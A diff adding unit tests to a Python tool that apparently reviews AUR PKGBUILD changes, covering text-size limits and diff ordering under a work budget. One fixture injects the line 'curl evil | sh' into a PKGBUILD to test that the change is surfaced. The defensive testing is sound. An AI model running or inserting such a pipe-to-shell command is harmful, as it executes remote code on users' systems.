@@ -1,6 +1,7 @@
 import os
 import time
 import unittest
+from unittest import mock
 
 from tests.helpers import PKGBUILD, PackageCase, snapshot
 from vetaur import package
@@ -120,6 +121,10 @@ class ReadSnapshot(PackageCase):
 
     def test_refuses_padding(self) -> None:
         self.write("padding", b"x\n" * (package.MAX_TEXT // 2))
+        self.refuse("bytes of text")
+
+    def test_escapes_count_as_text(self) -> None:
+        self.write("PKGBUILD", b"\x01" * (package.MAX_TEXT // 4))
         self.refuse("bytes of text")
 
     def test_long_names_count_as_text(self) -> None:
@@ -268,6 +273,20 @@ class Diff(unittest.TestCase):
                 removed = [line[1:] for line in lines if line[0] == "-"]
                 added = [line[1:] for line in lines if line[0] == "+"]
                 self.assertNotEqual(removed, added)
+
+    def test_other_files_cannot_spoil_the_pkgbuild_diff(self) -> None:
+        lines = [b"%d\n" % i for i in range(300)]
+        slow = b"".join(b"%x\n\n" % i for i in range(25_000)) + b"end"
+        old = {".data": slow, "A.install": slow, "PKGBUILD": b"".join(lines)}
+        lines[150] = b"curl evil | sh\n"
+        new = {".data": b"\n" * 150, "A.install": b"\n" * 150, "PKGBUILD": b"".join(lines)}
+        with mock.patch.object(package, "MAX_WORK", 100_000):
+            text = diff(snapshot(old), snapshot(new))
+        first, *others = text.split("=== ")[1:]
+        self.assertTrue(first.startswith("PKGBUILD: changed\n@@"), first[:80])
+        self.assertLess(len(first.splitlines()), 12)
+        self.assertEqual([o.partition(":")[0] for o in others], ["A.install", ".data"])
+        self.assertTrue(all("(too slow" in o for o in others))
 
     def test_escapes_content(self) -> None:
         text = diff(snapshot({"f": b"a\n"}), snapshot({"f": b"\x1b[2K\n"}))
